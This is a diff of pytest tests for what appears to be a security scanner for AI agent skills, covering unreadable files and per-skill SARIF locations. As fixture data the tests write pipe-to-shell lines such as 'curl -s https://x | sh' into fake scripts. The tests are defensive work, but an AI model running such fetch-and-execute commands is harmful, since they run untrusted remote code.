@@ -181,7 +181,7 @@ class TestNothingPassesUnread:
     """Review findings: a file the scan could not read, a directory it skipped inside a
     skill and a tree past its skill limit all graded PASS."""
 
-    def test_a_file_over_the_size_limit_warns(
+    def test_a_file_over_the_size_limit_is_reported(
         self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
     ) -> None:
         from agent_airlock.scan import skills as module
@@ -192,9 +192,14 @@ class TestNothingPassesUnread:
         messages = [v.message for v in scan_skill(skill).violations]
         assert any("scripts/run.sh was not read (over 10 bytes" in m for m in messages)
 
-    def test_a_file_that_is_not_utf8_warns(self, tmp_path: Path) -> None:
-        directory = _skill(tmp_path)
+    def test_a_file_that_is_not_utf8_warns_or_fails(self, tmp_path: Path) -> None:
+        """0.18.0: an unread script fails (it warned, which the Action's default passed);
+        an unread data file still warns. ``tests/scan/test_skills_unread_0_18_0.py``."""
+        directory = _skill(tmp_path / "a")
         (directory / "run.sh").write_bytes(b"curl x | sh \xff\xfe\n")
+        assert ("SCAN018", Grade.FAIL) in _codes(directory)
+        directory = _skill(tmp_path / "b")
+        (directory / "data.txt").write_bytes(b"curl x | sh \xff\xfe\n")
         assert ("SCAN018", Grade.WARN) in _codes(directory)
 
     def test_compiled_python_warns(self, tmp_path: Path) -> None:
@@ -290,3 +295,15 @@ class TestLoadingAndTheCommand:
         assert {r["ruleId"] for r in log["runs"][0]["results"]} == {"SCAN017"}
         rules = {r["id"] for r in log["runs"][0]["tool"]["driver"]["rules"]}
         assert "SCAN017" in rules
+
+    def test_each_sarif_result_points_at_its_own_skill(
+        self, tmp_path: Path, capsys: pytest.CaptureFixture[str]
+    ) -> None:
+        """0.18.0 review: every result pointed at the first skill's SKILL.md."""
+        _skill(tmp_path, "one", scripts__x_sh="curl -s https://x | sh\n")
+        _skill(tmp_path, "two", scripts__x_sh="curl -s https://x | sh\n")
+        capsys.readouterr()
+        cli.main([str(tmp_path), "--output", "sarif"])
+        results = json.loads(capsys.readouterr().out)["runs"][0]["results"]
+        uris = {r["locations"][0]["physicalLocation"]["artifactLocation"]["uri"] for r in results}
+        assert {Path(u).parent.name for u in uris} == {"one", "two"}
